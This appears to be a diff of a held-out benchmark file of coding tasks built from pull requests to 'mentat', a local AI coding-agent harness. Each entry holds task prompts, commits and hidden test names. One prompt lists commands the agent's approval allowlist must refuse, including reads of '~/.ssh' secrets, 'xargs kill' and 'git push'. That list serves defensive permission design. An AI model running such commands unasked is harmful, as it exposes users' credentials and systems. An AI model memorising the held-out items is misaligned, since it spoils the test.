-  "prompt": "Clicking \"Always\" on a piped or chained command currently remembers the exact command string, so slight variations keep prompting. Remember a prefix rule for each unlisted part of a safe chain instead.\n- Add `agent.split_chain(command)` splitting on unquoted `|`, `&&`, `||`, and `;` while stripping harmless `2>&1` and `>/dev/null`. Return `None` for commands with file redirects (`>`, `<`), command substitution (`$(...)` or backticks), background `&`, trailing operators, or multiple lines.\n- `remember_options(ui, command)` offers prefix rules (with `parts` listing each unlisted part's prefix, skipping parts already on the allowlist like `grep`; e.g. `ps aux | grep ...` yields `{\"kind\": \"prefix\", \"rule\": \"ps\", \"parts\": [\"ps\"]}`, and `git fetch origin && git checkout -b ...` yields `parts` `[\"git fetch\", \"git checkout\"]`). Fall back to an exact rule if any part cannot be a safe prefix.\n- `remember(ui, scope, option)` saves each part as its own prefix rule.\n- `remembered(ui, command)` returns true when every part of a safe chain is allowlisted or covered by a remembered prefix, while still refusing chains with uncovered parts (e.g. `xargs kill`, `git push`), file writes (`>`), secrets (`~/.ssh/...`), or always-ask commands (`git branch -D`).",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_command_rules.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr153",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 153,
-  "title": "Prep review A/B: same-model review without reload, bench --reviewer",
-  "base": "3e54efda5820bae8f538972c2b4d66d9bbfa7c03",
-  "reference_commit": "2e4b9ab5d49f7edb7bcb39164ea65c627a38d6c2",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "src/mentat/reviewer.py"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_reviewer.py::test_same_model_review_keeps_model_loaded"
-  ],
-  "fail_to_pass": [
-   "tests/test_reviewer.py::test_same_model_review_keeps_model_loaded"
-  ],
-  "prompt": "When the reviewer is set to the same model as the worker, `reviewer.ask()` currently reloads the model at `REVIEW_CTX` (8k) and unloads it afterwards with `keep_alive: 0`. Support keeping the worker model loaded when `num_ctx` is supplied.\n- Add an optional `num_ctx` parameter to `reviewer.ask(...)`.\n- When `num_ctx` is passed (same-model review), send `options.num_ctx = num_ctx` and omit `keep_alive` from the request JSON.\n- When `num_ctx` is omitted (cross-model review), keep sending `keep_alive: 0` and `options.num_ctx = reviewer.REVIEW_CTX`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_plan.py",
-   "tests/test_reviewer.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
   "id": "pr150",
   "kind": "pr",
   "author": "claude",
@@ -964,40 +469,6 @@
    "tests/test_progress_steer.py"
   ],
   "split": "dev-pr"
- },
- {
-  "id": "pr148",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 148,
-  "title": "Step times include thinking; conductor won't restart a busy worker on a question (0.1.204)",
-  "base": "832d5d51bde75cf93015ccf1790badb0eabf2006",
-  "reference_commit": "8ca979077029aa8f2b05f711f76d689ed1b8086b",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "run_started"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_conductor_hangs.py::test_status_line_has_run_time_and_step_count tests/test_conductor_hangs.py::test_status_question_does_not_restart_a_busy_worker tests/test_conductor_hangs.py::test_worker_log_has_a_timeline"
-  ],
-  "fail_to_pass": [
-   "tests/test_conductor_hangs.py::test_status_line_has_run_time_and_step_count",
-   "tests/test_conductor_hangs.py::test_status_question_does_not_restart_a_busy_worker",
-   "tests/test_conductor_hangs.py::test_worker_log_has_a_timeline"
-  ],
-  "prompt": "During a run with many fast read/search calls, the step list shows 0.0s per step (hiding model think time), the conductor's live status has no elapsed time or tool count, and status questions like \"everything is 0.0 seconds, another bug\" or \"do you know what is going on?\" cause the front model to call `restart_worker` or `retry_step` on a healthy worker.\n- Do not let front-model `restart_worker` or `retry_step` kill/retry a busy worker that showed recent progress unless the user actually asked for a retry/restart/stop; instead return a reply starting with `\"It is still working, so I left it running.\"`.\n- Track `orchestrator.run_started` (epoch timestamp) and include elapsed time (formatted like `running 3m 5s`), tool call count (e.g. `24 tool calls`), and the latest tool name in `orchestrator.status_line()`.\n- Save the worker's `timeline` list (entries with `at`, `tool`, `status`) in `agent.save_worker_log(...)` JSON output.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_conductor_hangs.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
  },
  {
   "id": "pr146",
@@ -1081,153 +552,6 @@
   "split": "dev-pr"
  },
  {
-  "id": "pr125",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 125,
-  "title": "Worker activity as a step list in the chat; don't resume stopped requests (0.1.199)",
-  "base": "97dbecd9e4c521f80d961c72136dc92593306ef6",
-  "reference_commit": "deeab3edd9fef0e7d984f141d83d88738290ff23",
-  "scope": [
-   "scripts/uicheck/recipes/worker-steps.json",
-   "scripts/uicheck/run.mjs",
-   "scripts/uicheck/serve.py",
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.html",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_stop_orchestrator.py::test_each_worker_run_is_announced tests/test_stop_orchestrator.py::test_stopped_request_is_marked_and_its_actions_carried tests/test_stop_orchestrator.py::test_tool_end_closes_each_step"
-  ],
-  "fail_to_pass": [
-   "tests/test_stop_orchestrator.py::test_each_worker_run_is_announced",
-   "tests/test_stop_orchestrator.py::test_stopped_request_is_marked_and_its_actions_carried",
-   "tests/test_stop_orchestrator.py::test_tool_end_closes_each_step"
-  ],
-  "prompt": "After pressing Stop, dispatching a new message hands the stopped request to the next worker as plain history, so the worker redoes the stopped task. Also emit structured per-run and tool-end events so the panel can show each worker run as a step list.\n- In the next worker's brief after a cancelled run, state `do NOT redo or resume`, mark the cancelled turn `STOPPED before finishing`, include the stopped worker's recorded actions as fact (e.g. `edit rail.css (ok)`), and end the brief with the new user request.\n- Emit `{\"type\": \"run_start\", \"run\": <1-based n>, \"kind\": \"new\", \"title\": <first line>}` from `Orchestrator` for each worker run.\n- Have `JsonUI.tool_end(name, status, detail)` emit `{\"type\": \"tool_end\", \"name\": name, \"status\": status, \"detail\": detail}`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_stop_orchestrator.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr120",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 120,
-  "title": "Graceful recovery: ride out Ollama outages, report tasks cut off by a crash or reload",
-  "base": "8f2d9d474f48f926fe58052700444011bba8fed0",
-  "reference_commit": "97dbecd9e4c521f80d961c72136dc92593306ef6",
-  "scope": [
-   "src/mentat/agent.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "mark_inflight"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_graceful_recovery.py::test_incognito_writes_no_marker tests/test_graceful_recovery.py::test_ollama_drop_mid_run_waits_and_redoes_the_step tests/test_graceful_recovery.py::test_ollama_that_never_returns_gives_a_clear_error tests/test_graceful_recovery.py::test_restart_mid_task_reports_where_it_stopped tests/test_graceful_recovery.py::test_stop_works_while_waiting_for_ollama tests/test_graceful_recovery.py::test_stream_cut_mid_reply_is_an_outage_not_an_empty_answer"
-  ],
-  "fail_to_pass": [
-   "tests/test_graceful_recovery.py::test_incognito_writes_no_marker",
-   "tests/test_graceful_recovery.py::test_ollama_drop_mid_run_waits_and_redoes_the_step",
-   "tests/test_graceful_recovery.py::test_ollama_that_never_returns_gives_a_clear_error",
-   "tests/test_graceful_recovery.py::test_restart_mid_task_reports_where_it_stopped",
-   "tests/test_graceful_recovery.py::test_stop_works_while_waiting_for_ollama",
-   "tests/test_graceful_recovery.py::test_stream_cut_mid_reply_is_an_outage_not_an_empty_answer"
-  ],
-  "prompt": "When Ollama drops, restarts, returns HTTP 5xx, or cuts a stream mid-reply, mentat aborts the whole task; and when the agent process is killed or VS Code reloads mid-task, the user gets no note about what was interrupted or changed.\n- Ride out transient Ollama outages (connection refused/reset, HTTP 500, or a stream that closes before `done: true`): wait up to `agent.OLLAMA_WAIT_SECONDS` polling `agent.ollama.running()`, then redo the step. Report infos containing `\"lost the connection to Ollama\"` and `\"Ollama is back; redoing the step\"`. If Ollama doesn't return in time, raise `RuntimeError` matching `\"did not come back.*Edits made so far are kept\"`. If `a.cancel` is set while waiting, return `\"(Stopped by the person before finishing.)\"`.\n- Add `Agent.mark_inflight(task)` writing `<session>.inflight.json` (skip when `incognito` is true). On the next `json_repl` start with an existing marker, remove the marker, keep existing edits and avoid duplicating the user message in `restored`, emit `{\"type\": \"interrupted\", \"text\": note}` (mentioning the task text, changed files from git, and `continue`), and append `note` as the last assistant message in `restored`. A clean restart emits no `interrupted` event.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_graceful_recovery.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr119",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 119,
-  "title": "Conductor handles a stuck worker by itself: retry, restart with note, stop",
-  "base": "aa3aa9bd1b2b1a6c2928d05b86fa359c885c479f",
-  "reference_commit": "d3633cb2b202092587a3ad5177b63ab5039e9616",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "MAX_RESTARTS",
-   "stop_worker"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_conductor_hangs.py::test_conductor_gives_up_after_max_restarts tests/test_conductor_hangs.py::test_conductor_retries_then_restarts_a_stuck_worker tests/test_conductor_hangs.py::test_front_model_can_restart_and_stop tests/test_conductor_hangs.py::test_retry_interrupts_a_running_command tests/test_conductor_hangs.py::test_typed_retry_goes_straight_to_the_worker tests/test_conductor_hangs.py::test_waiting_on_the_person_is_not_a_stall"
-  ],
-  "fail_to_pass": [
-   "tests/test_conductor_hangs.py::test_conductor_gives_up_after_max_restarts",
-   "tests/test_conductor_hangs.py::test_conductor_retries_then_restarts_a_stuck_worker",
-   "tests/test_conductor_hangs.py::test_front_model_can_restart_and_stop",
-   "tests/test_conductor_hangs.py::test_retry_interrupts_a_running_command",
-   "tests/test_conductor_hangs.py::test_typed_retry_goes_straight_to_the_worker",
-   "tests/test_conductor_hangs.py::test_waiting_on_the_person_is_not_a_stall"
-  ],
-  "prompt": "When a worker stops making progress, the user sees a \"might be hung\" bar and typing \"do last step again\" does nothing (and Retry can't interrupt a running shell command). Have the conductor manage stuck workers automatically and wire up retry/restart/stop controls.\n- In `Workspace.run_command`, honour `ws.retry` (`threading.Event`): interrupt the running command process group, clear `ws.retry`, and return a string starting with `\"INTERRUPTED after\"`.\n- Run a watchdog alongside each worker using `orchestrator.STALL_SECONDS` (no activity while not waiting on the user). On the first stall, emit a `conductor: no progress` / `retrying the stuck step` note and retry the step; on the next stall, emit `conductor: restarting the worker` and spawn a fresh worker whose brief contains `\"stopped and restarted because: no progress\"` plus the original request; never emit `\"might be hung\"`. After `orchestrator.MAX_RESTARTS` restarts, stop the run with `cancelled=True` and summary containing `\"Stopped by mentat's conductor\"`, setting `orch.busy = False`.\n- Do not treat `ui.waiting` (waiting on the person) as a stall.\n- Typed requests like `\"do last step again\"` trigger retry directly without calling the front model, returning `\"Retrying the worker's current step...\"` and setting `active_worker.retry`.\n- Give the front model `restart_worker(note)` (returning `\"Restarting the worker...\"` and passing `note` in the new worker's brief) and `stop_worker` (returning `\"Stopping the worker...\"`, ending cancelled).",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_conductor_hangs.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr116",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 116,
-  "title": "Fix hours-long hang on approval in orchestrator mode; hard command timeouts; answer status mid-run",
-  "base": "157cbb6a777c1fd461914f9330aae40f03a8faf2",
-  "reference_commit": "6d62bea4a7790ec017ee52fe6c5325b45d6328e3",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_hang_regressions.py::test_approval_never_lost_to_main_loop 'tests/test_hang_regressions.py::test_bare_file_path_is_read_not_run[/bin/bash -c \"notes/rail.css\"]' 'tests/test_hang_regressions.py::test_bare_file_path_is_read_not_run[bash -c notes/rail.css]' 'tests/test_hang_regressions.py::test_bare_file_path_is_read_not_run[notes/rail.css]' tests/test_hang_regressions.py::test_silent_command_times_out_and_kills_children tests/test_hang_regressions.py::test_status_question_answered_while_worker_waits_for_approval tests/test_hang_regressions.py::test_waiting_on_person_sends_heartbeats"
-  ],
-  "fail_to_pass": [
-   "tests/test_hang_regressions.py::test_approval_never_lost_to_main_loop",
-   "tests/test_hang_regressions.py::test_bare_file_path_is_read_not_run[/bin/bash -c \"notes/rail.css\"]",
-   "tests/test_hang_regressions.py::test_bare_file_path_is_read_not_run[bash -c notes/rail.css]",
-   "tests/test_hang_regressions.py::test_bare_file_path_is_read_not_run[notes/rail.css]",
-   "tests/test_hang_regressions.py::test_silent_command_times_out_and_kills_children",
-   "tests/test_hang_regressions.py::test_status_question_answered_while_worker_waits_for_approval",
-   "tests/test_hang_regressions.py::test_waiting_on_person_sends_heartbeats"
-  ],
-  "prompt": "In orchestrator mode, a worker waiting for command approval can hang for hours because the worker's wait and `json_repl`'s main loop share one input queue: approval clicks can be swallowed by the main loop, and mid-run status questions are held away from the front model. Also, silent commands (or ones with a child holding stdout open) never time out, and bare file paths hit the approval card instead of being read.\n- Route card replies (`approval`, etc.) directly to the waiting worker by id so they are never lost to the main loop, while leaving mid-run `task` messages for the front model.\n- While a worker waits for approval, answer status questions like `\"what is going on?\"` via `orch_reply` naming what it waits on (containing `\"waiting for the person to approve the command\"` and the command), and still accept the approval click afterwards.\n- While waiting on the person, emit `heartbeat` events every `agent.HEARTBEAT_SECONDS` with `\"what\": \"person\"`; cancelling during approval returns `\"STOPPED by the person before the command ran\"`.\n- Enforce a hard timeout in `run_command` even when output is silent or a child keeps stdout open: emit `command` heartbeats, kill the whole process group on timeout, and return `\"TIMED OUT after <N> seconds\"`.\n- Detect a bare file path passed to `run_command` (including `bash -c <file>` and `/bin/bash -c \"<file>\"`): read the file instead of prompting for approval and return `\"error: [fix-arg] NOT RUN: <path> is a file, not a command\"` with the file contents.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_hang_regressions.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
   "id": "pr109",
   "kind": "pr",
   "author": "agy",
@@ -1257,36 +581,6 @@
   "split": "dev-pr"
  },
  {
-  "id": "pr108",
-  "kind": "pr",
-  "author": "agy",
-  "pr": 108,
-  "title": "Async background worker & queue-free orchestrator chat (#62) (0.1.192)",
-  "base": "2c5c0e5696a5c8d827727586548af96cbddbec1c",
-  "reference_commit": "979823f7d96542d5bfebfc380c346453ba68b0b3",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_agent.py::test_async_orchestrator_answers_while_worker_runs"
-  ],
-  "fail_to_pass": [
-   "tests/test_agent.py::test_async_orchestrator_answers_while_worker_runs"
-  ],
-  "prompt": "In orchestrator mode, `worker.run()` runs synchronously on the main loop thread, so messages typed while a worker is busy are queued as Steer instead of reaching the orchestrator immediately.\n- Add `Orchestrator.submit(text, on_done=None)` so dispatching a worker runs on a background thread and immediately returns `(None, True)`; when the worker finishes, call `on_done(summary, cancelled, actions)`.\n- While that worker is still running, calling `orch.submit(\"what is going on?\")` must not block on the worker: return the front model's reply immediately as `(reply, True)`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_agent.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
   "id": "pr107",
   "kind": "pr",
   "author": "agy",
@@ -1313,411 +607,6 @@
    "tests/test_agent.py"
   ],
   "split": "dev-pr"
- },
- {
-  "id": "pr106",
-  "kind": "pr",
-  "author": "agy",
-  "pr": 106,
-  "title": "KV-cache harness: stable prompt prefix (#83), unified Ollama options (#84), chunked trim (#85)",
-  "base": "7299146c36bb4e5ccea921175ebb3222464bb273",
-  "reference_commit": "ccfc4abed41db51baf942aa0fedd769dc00c4f78",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/ollama.py",
-   "src/mentat/orchestrator.py",
-   "src/mentat/reviewer.py"
-  ],
-  "new_names": [
-   "DEFAULT_NUM_CTX",
-   "chat_options",
-   "git_status_note"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_agent.py::test_kv_cache_prefix_options_and_chunked_trim"
-  ],
-  "fail_to_pass": [
-   "tests/test_agent.py::test_kv_cache_prefix_options_and_chunked_trim"
-  ],
-  "prompt": "Three KV-cache optimizations for local Ollama runs:\n1. Keep the system prompt byte-identical across turns by removing volatile `Git status:` output from `agent.project_context(root)` and providing `agent.git_status_note(root)` returning the current git status (including untracked/dirty files) separately.\n2. Add `ollama.DEFAULT_NUM_CTX` and `ollama.chat_options(num_ctx=None, **extra)` returning `{\"num_ctx\": DEFAULT_NUM_CTX}` by default (or the given `num_ctx` plus any extra keyword arguments such as `temperature=0`), and use consistent options across agent, orchestrator, and reviewer calls.\n3. Make `Agent.trim()` mask old tool outputs in chunks (dropping from over 75% budget down to ~55% in one pass using `\"(old output removed to save space)\"`) instead of trimming a single item per turn.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_agent.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr105",
-  "kind": "pr",
-  "author": "agy",
-  "pr": 105,
-  "title": "Split webview out of extension.js into media/panel.{html,css,js} (#70) (0.1.191)",
-  "base": "8374b4170a7026cf029e3f865d0240271543deb5",
-  "reference_commit": "7299146c36bb4e5ccea921175ebb3222464bb273",
-  "scope": [
-   "scripts/preview_ui.py",
-   "scripts/uicheck/serve.py",
-   "scripts/webcheck.mjs",
-   "vscode-extension/extension.js",
-   "vscode-extension/media/panel.css",
-   "vscode-extension/media/panel.html",
-   "vscode-extension/media/panel.js",
-   "vscode-extension/package.json",
-   "vscode-extension/webview.js"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_agent.py::test_extension_js_badge_behavior tests/test_agent.py::test_vsix_in_sync"
-  ],
-  "fail_to_pass": [
-   "tests/test_agent.py::test_extension_js_badge_behavior",
-   "tests/test_agent.py::test_vsix_in_sync"
-  ],
-  "prompt": "Split the webview out of extension.js. Why: the code is about 3,000 lines, and roughly 1,700 of them are the webview HTML, CSS and JS inside one template literal with doubled escapes (`\\\\n`). Small models (and every agent) fail exact-match edits there and can not read it whole. Move the webview into the code, the code and the code, loaded with `asWebviewUri` and a CSP nonce. Keep the code for the provider and commands only. Update `scripts/webcheck.mjs`, the uicheck recipes and the code. No behaviour change: uicheck must pass before and after. **How to work it:** read AGENTS.md and HANDOFF.md first. Branch from the latest origin/main (`<agent>/<topic>`), push after each step, and open a draft PR early. CI \"checks\" must pass, and the person merges. Offline only: nothing but 127.0.0.1. --- _Generated by [Claude Code](https://claude.ai/code)_",
-  "prompt_source": "issue #70",
-  "reviewed": false,
-  "hidden_tests": [
-   "tests/test_agent.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr97",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 97,
-  "title": "Dev channel: Try PR in a separate 'mentat dev' profile (0.1.184)",
-  "base": "293c65df5f4e8d8ff51115a315e037d6c6312fca",
-  "reference_commit": "0579ff07260103b5b6d4c926d8120076b799f4bb",
-  "scope": [
-   "src/mentat/cli.py",
-   "src/mentat/devchannel.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "DEV_NAME",
-   "add_profile",
-   "devchannel",
-   "profile_exists",
-   "repack_vsix",
-   "set_profile_cli"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_devchannel.py::test_extension_reads_channel_and_uses_prod_cli_for_try tests/test_devchannel.py::test_profile_registration_and_cli_setting"
-  ],
-  "fail_to_pass": [
-   "tests/test_devchannel.py::test_extension_reads_channel_and_uses_prod_cli_for_try",
-   "tests/test_devchannel.py::test_profile_registration_and_cli_setting"
-  ],
-  "prompt": "Trying a PR build today replaces the person's real mentat extension and CLI. Add a dev channel: a new module `src/mentat/devchannel.py` that installs a PR build as a separate extension inside its own VS Code profile, leaving the normal install alone.\n- Constants: `devchannel.PROFILE` is the profile name `\"mentat dev\"`, and `devchannel.DEV_NAME` is the dev extension's package name (not `mentat-agent`).\n- `repack_vsix(src, dst, channel)` copies a vsix to `dst` and returns `dst`: `extension/package.json` gets `name` = `DEV_NAME` and `displayName` = `\"mentat dev\"`; the `Id` of the `<Identity>` in `extension.vsixmanifest` becomes `DEV_NAME` (no `Id=\"mentat-agent\"` left); `extension/channel.json` holds the `channel` dict as JSON; every other file is copied unchanged.\n- `add_profile(user_dir)` registers the profile in `<user_dir>/globalStorage/storage.json` under `userDataProfiles` (an entry with `name` = `PROFILE` and location `mentat-dev`), creating the file if needed. Calling it twice adds one entry. `profile_exists(user_dir)` says whether it is registered.\n- `set_profile_cli(user_dir, cli)` writes `<user_dir>/profiles/mentat-dev/settings.json` with `\"mentat.command\"` = the cli path plus the existing privacy settings (so `telemetry.telemetryLevel` is `\"off\"`). The normal `<user_dir>/settings.json` is never touched.\n- In `vscode-extension/extension.js`, read the channel file from `path.join(__dirname, \"channel.json\")`, and run Try PR through the normal install's CLI with `cp.execFile(prodMentat(), [\"try\", ...])` (add a `prodMentat()` helper). Add a `mentat try [N|main]` CLI command that installs the PR (or main) into the dev profile.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_devchannel.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr89",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 89,
-  "title": "Incognito chats and history cleanup (0.1.179)",
-  "base": "0319d4ccb90de0ac9cf008cdde726543746b1783",
-  "reference_commit": "feda402398bb6999c66f1a4c4775549d9f83956c",
-  "scope": [
-   "scripts/uicheck/recipes/incognito-history.json",
-   "scripts/uicheck/serve.py",
-   "src/mentat/agent.py",
-   "src/mentat/cli.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/package.json",
-   "vscode-extension/settings/panel.js"
-  ],
-  "new_names": [
-   "delete_sessions",
-   "history_days",
-   "set_incognito"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_agent.py::test_delete_clear_and_prune_history tests/test_agent.py::test_incognito_chat_saves_nothing tests/test_agent.py::test_json_repl_incognito_and_delete"
-  ],
-  "fail_to_pass": [
-   "tests/test_agent.py::test_delete_clear_and_prune_history",
-   "tests/test_agent.py::test_incognito_chat_saves_nothing",
-   "tests/test_agent.py::test_json_repl_incognito_and_delete"
-  ],
-  "prompt": "Add incognito (\"ghost\") chats that write nothing to disk, plus history deletion and age-based pruning.\n- Add `Agent.set_incognito(on)`: turning it on files the current normal chat in history, starts a blank chat without writing the session file, returns `True`, and keeps `incognito=True` across `reset()` without saving anything (no session file, no history entry, nothing containing the chat text). Turning it off returns `True` (or `False` if already off) and restores normal mode.\n- Add `Agent.delete_sessions(ids)` deleting only valid matching history IDs (ignoring traversal like `../sess` and unknown IDs) and returning the count deleted. Support `a.history_days` so `list_sessions()` hides entries older than that many days. Have `clear_history()` clear history and worker logs under `worker_log_dir(session_file)`.\n- In `json_repl`, include `incognito` on the initial `ready` event, handle `{\"type\": \"set_incognito\", \"on\": bool}` (emitting `{\"type\": \"incognito\", \"on\": bool}`), and handle `{\"type\": \"delete_sessions\", \"ids\": [...]}` (emitting a `sessions` event with the remaining sessions list).",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_agent.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr79",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 79,
-  "title": "Harness fixes from a real gemma run: fewer needless steps, review after step runs",
-  "base": "2df6cb96766c032ef29d70d6a6db4d04a3e88567",
-  "reference_commit": "74e54f26a9a51f2c6644110be1d07027e634b34d",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/orchestrator.py",
-   "src/mentat/plan.py"
-  ],
-  "new_names": [],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_plan.py::test_plan_is_big_for_huge_files_or_many_files tests/test_plan.py::test_step_run_gets_one_review_of_the_whole_diff"
-  ],
-  "fail_to_pass": [
-   "tests/test_plan.py::test_plan_is_big_for_huge_files_or_many_files",
-   "tests/test_plan.py::test_step_run_gets_one_review_of_the_whole_diff"
-  ],
-  "prompt": "Two follow-up harness fixes for step-by-step plans:\n1. Refine `plan.check` big-plan sizing so a single huge file (>1500 lines) with few steps (e.g. 4) runs in one worker (`p.big` false), while a huge file plus another file, a huge file with many steps (e.g. 6), or 4+ files still mark `p.big` true.\n2. In `Orchestrator`, when running a multi-step big plan, run one cross-family review after all steps finish over the combined diff of every step (instead of zero reviews or per-step reviews). If the reviewer reports problems, run one repair worker carrying those findings and mark `(review fixes)` in the summary.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_plan.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr78",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 78,
-  "title": "Cross-family reviewer: another model reviews the diff once per task (#76)",
-  "base": "3196a7268dfee91ca65a1569c146d77c65c38b19",
-  "reference_commit": "2df6cb96766c032ef29d70d6a6db4d04a3e88567",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/cli.py",
-   "src/mentat/orchestrator.py",
-   "src/mentat/reviewer.py",
-   "tests/conftest.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "reviewer"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_reviewer.py::test_parse_answers tests/test_reviewer.py::test_pick_prefers_other_family tests/test_reviewer.py::test_review_pass_and_skip tests/test_reviewer.py::test_review_problems_get_exactly_one_repair_round"
-  ],
-  "fail_to_pass": [
-   "tests/test_reviewer.py::test_parse_answers",
-   "tests/test_reviewer.py::test_pick_prefers_other_family",
-   "tests/test_reviewer.py::test_review_pass_and_skip",
-   "tests/test_reviewer.py::test_review_problems_get_exactly_one_repair_round"
-  ],
-  "prompt": "A model reviewing its own edits misses its own blind spots. Add a cross-family reviewer (`mentat.reviewer`) that reviews the diff once per task after checks pass and gives the worker at most one repair round.\n- `reviewer.family(model)` returns the family prefix (e.g. `gpt-oss:20b` -> `gpt`, `qwen3.5:9b` -> `qwen`). `reviewer.pick(worker_model, installed, setting=\"auto\")` picks an installed non-embedding model from a different family (e.g. `gemma4:12b` -> `qwen3.5:9b`, `qwen3.5:9b` -> `gemma4:12b`), returns `None` when none exists or `setting == \"off\"`, and honours an explicit model name.\n- `reviewer.parse(text)` strips `<think>...</think>`, returning `(True, [])` for `PASS` and `(False, [items...])` for `PROBLEMS:` bullet lines.\n- When the reviewer reports problems on a run with edits, feed the problem list back to the worker as a user message for exactly one repair round (no second review). On `PASS`, record action `{\"kind\": \"command\", \"what\": \"review: <model>\", \"status\": \"ok\", \"detail\": \"PASS\"}`; when skipped (no other-family model installed), record an action with `\"what\": \"review\"` and `\"status\": \"declined\"`.",
-  "prompt_source": "reviewed",
-  "reviewed": true,
-  "hidden_tests": [
-   "tests/test_reviewer.py"
-  ],
-  "split": "blind-heldout-v2",
-  "heldout": true
- },
- {
-  "id": "pr77",
-  "kind": "pr",
-  "author": "claude",
-  "pr": 77,
-  "title": "Run checks after edits and repair failures automatically (#75)",
-  "base": "affb963214230b4b7d2f475f806260c88dd1e263",
-  "reference_commit": "3196a7268dfee91ca65a1569c146d77c65c38b19",
-  "scope": [
-   "src/mentat/agent.py",
-   "src/mentat/checks.py",
-   "src/mentat/cli.py",
-   "src/mentat/orchestrator.py",
-   "vscode-extension/extension.js",
-   "vscode-extension/package.json"
-  ],
-  "new_names": [
-   "MAX_TRIES",
-   "auto_checks"
-  ],
-  "check": [
-   "uv run --group dev pytest -q -p no:cacheprovider tests/test_checks.py::test_detect_finds_checks_without_setup tests/test_checks.py::test_failing_check_is_repaired tests/test_checks.py::test_gives_up_after_three_tries tests/test_checks.py::test_no_checks_when_disabled_or_nothing_changed"
-  ],
-  "fail_to_pass": [
-   "tests/test_checks.py::test_detect_finds_checks_without_setup",
-   "tests/test_checks.py::test_failing_check_is_repaired",
